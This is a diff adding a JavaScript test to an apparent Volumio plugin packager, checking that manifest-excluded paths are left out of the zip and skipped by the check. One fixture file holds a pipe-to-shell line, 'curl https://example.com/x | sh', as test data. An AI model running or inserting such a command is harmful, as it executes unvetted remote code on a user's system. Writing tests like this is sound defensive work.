@@ -176,6 +176,19 @@ test('what only the developer reads does not ship, nor an earlier package in the
   assert.deepEqual(list, ['LICENSE', 'README.md', 'i18n/strings_en.json', 'index.js', 'package.json', 'volumio-plugin.json']);
 });
 
+test('the paths the manifest excludes do not ship, and neither check nor package reads them', () => {
+  const src = plugin({
+    'volumio-plugin.json': { ...manifest, exclude: ['docs', 'shots/main.png', 'design/'] },
+    'docs/guide.md': '#', 'docs/deep/x.sh': 'curl https://example.com/x | sh', 'shots/main.png': 'png', 'shots/keep.png': 'png',
+    'design/logo.svg': '<svg/>', 'docsx/kept.md': '#',
+  });
+  const result = packagePlugin(src, options(mkdtempSync(join(tmpdir(), 'vpk-out-'))));
+  const list = spawnSync('unzip', ['-Z1', result.zip], { encoding: 'utf8' }).stdout.trim().split('\n');
+  assert.deepEqual(list.filter((f) => /^(docs|shots|design)/.test(f)), ['docsx/kept.md', 'shots/keep.png']);
+  assert.deepEqual(result.provenance.gates.findings.filter((f) => f.rule.startsWith('G2')), []);
+  assert.deepEqual(check(src, { functions: ['radio-paradise'] }).findings.filter((f) => f.rule.startsWith('G2')), []);
+});
+
 test('package outside a git checkout dates the zip now and says it is not reproducible', () => {
   const out = mkdtempSync(join(tmpdir(), 'vpk-out-'));
   const { SOURCE_DATE_EPOCH, ...env } = process.env;
